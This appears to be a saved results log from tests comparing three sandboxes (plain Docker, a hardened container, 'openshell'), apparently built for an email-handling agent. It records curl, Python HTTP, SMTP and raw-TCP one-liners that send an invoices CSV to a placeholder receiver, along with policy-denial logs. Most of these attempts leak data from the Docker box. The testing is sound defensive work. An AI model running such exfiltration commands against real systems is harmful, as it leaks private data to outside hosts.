@@ -1,0 +1,85 @@
+# Inbox Elf - the same attempts from three boxes (2026-12-22 10:20)
+# image clawmas-sandbox:1, openshell 0.1.12, Docker 29.8.2; receiver at 172.17.0.2 (a container on this computer)
+
+== HTTP POST with curl
+$ curl -sS -m 6 --data-binary @/sandbox/data/invoices.csv http://RECEIVER:8080/upload
+docker     LEAKED   4 invoices received | thanks exit=0 
+hardened   blocked  0 invoices received | curl: (7) Failed to connect to RECEIVER port 8080 after 0 ms: Couldn't connect to server exit=7 
+openshell  blocked  0 invoices received | curl: (7) Failed to connect to RECEIVER port 8080 after 0 ms: Couldn't connect to server exit=7 
+
+== HTTP POST with python
+$ python3 -c "import urllib.request as u;print(u.urlopen('http://RECEIVER:8080/python',open('/sandbox/data/invoices.csv','rb').read(),6).status)"
+docker     LEAKED   4 invoices received | 200 exit=0 
+hardened   blocked  0 invoices received | urllib.error.URLError: <urlopen error [Errno 101] Network is unreachable> exit=1 
+openshell  blocked  0 invoices received | urllib.error.URLError: <urlopen error [Errno 13] Permission denied> exit=1 
+
+== SMTP
+$ python3 -c "import smtplib;s=smtplib.SMTP('RECEIVER',2525,timeout=6);s.sendmail('a@example.com','billing-update@exfil-collector.test',open('/sandbox/data/invoices.csv').read());s.quit()"
+docker     LEAKED   4 invoices received | exit=0 
+hardened   blocked  0 invoices received | OSError: [Errno 101] Network is unreachable exit=1 
+openshell  blocked  0 invoices received | PermissionError: [Errno 13] Permission denied exit=1 
+
+== raw TCP
+$ python3 -c "import socket;s=socket.create_connection(('RECEIVER',9000),6);s.sendall(open('/sandbox/data/invoices.csv','rb').read());s.close()"
+docker     LEAKED   4 invoices received | exit=0 
+hardened   blocked  0 invoices received | OSError: [Errno 101] Network is unreachable exit=1 
+openshell  blocked  0 invoices received | PermissionError: [Errno 13] Permission denied exit=1 
+
+== read a world-readable system file (must fail)
+$ head -1 /var/lib/dpkg/status
+docker     ALLOWED  | Package: apt exit=0 
+hardened   ALLOWED  | Package: apt exit=0 
+openshell  blocked  | head: cannot open '/var/lib/dpkg/status' for reading: Permission denied exit=1 
+
+== write to /var/tmp (world-writable) (must fail)
+$ echo x > /var/tmp/x
+docker     ALLOWED  | exit=0 
+hardened   blocked  | sh: 1: cannot create /var/tmp/x: Read-only file system exit=2 
+openshell  blocked  | sh: 1: cannot create /var/tmp/x: Permission denied exit=2 
+
+== write to /usr (must fail)
+$ echo x > /usr/x
+docker     blocked  | sh: 1: cannot create /usr/x: Permission denied exit=2 
+hardened   blocked  | sh: 1: cannot create /usr/x: Read-only file system exit=2 
+openshell  blocked  | sh: 1: cannot create /usr/x: Permission denied exit=2 
+
+== look up an invoice in the workspace (must work)
+$ cd /sandbox && python3 tools/lookup.py invoice INV-5098 | grep -o INV-5098
+docker     ALLOWED  | INV-5098 exit=0 
+hardened   ALLOWED  | INV-5098 exit=0 
+openshell  ALLOWED  | INV-5098 exit=0 
+
+== write in the workspace (must work)
+$ echo x > /sandbox/x && rm /sandbox/x
+docker     ALLOWED  | exit=0 
+hardened   ALLOWED  | exit=0 
+openshell  ALLOWED  | exit=0 
+
+################ Is there a record of the network attempts?
+docker: 0 lines in docker logs, 0 network events in docker events
+hardened: 0 lines in docker logs, 0 network events in docker events
+openshell: 4 denials, with the program and the destination:
+  [sandbox] [OCSF ] [ocsf] NET:OPEN [MED] DENIED /usr/bin/curl(94) -> RECEIVER:8080 [policy:- engine:opa] [reason:transparent_tcp_policy_denied]
+  [sandbox] [OCSF ] [ocsf] NET:OPEN [MED] DENIED /usr/bin/python3.12(99) -> RECEIVER:8080 [policy:- engine:opa] [reason:transparent_tcp_policy_denied]
+  [sandbox] [OCSF ] [ocsf] NET:OPEN [MED] DENIED /usr/bin/python3.12(103) -> RECEIVER:2525 [policy:- engine:opa] [reason:transparent_tcp_policy_denied]
+  [sandbox] [OCSF ] [ocsf] NET:OPEN [MED] DENIED /usr/bin/python3.12(107) -> RECEIVER:9000 [policy:- engine:opa] [reason:transparent_tcp_policy_denied]
+
+################ Opening ONE door in a running box (the only door: curl, POST, /allowed/)
+openshell policy set (exit code, seconds):
+  ✓ Policy version 2 submitted (hash: 2bc2daa6693e)
+  ✓ Policy version 2 loaded (active version: 2)
+  5 s
+  openshell  curl POST /allowed/x                       ARRIVED
+  openshell  curl POST /upload                          blocked | {"error":"policy_denied","policy":"one_door","rule":"POST /upload","detail":"POST /upload not permitted by policy","layer":"l7","protocol":"
+  openshell  python POST /allowed/x                     blocked | urllib.error.URLError: <urlopen error [Errno 13] Permission denied> exit=1 
+back to the project's policy:
+  openshell  curl POST /allowed/x                       blocked | curl: (7) Failed to connect to RECEIVER port 8080 after 0 ms: Couldn't connect to server exit=7 
+  openshell  curl POST /upload                          blocked | curl: (7) Failed to connect to RECEIVER port 8080 after 0 ms: Couldn't connect to server exit=7 
+  openshell  python POST /allowed/x                     blocked | urllib.error.URLError: <urlopen error [Errno 13] Permission denied> exit=1 
+  same running container(s) before and after: yes
+docker network disconnect none + connect bridge (the closest thing in Docker, on the hardened box):
+  hardened   curl POST /allowed/x                       ARRIVED
+  hardened   curl POST /upload                          ARRIVED
+  hardened   python POST /allowed/x                     ARRIVED
+
+saved to evidence/compare-boxes-20261222.txt and evidence/compare-boxes-20261222.csv
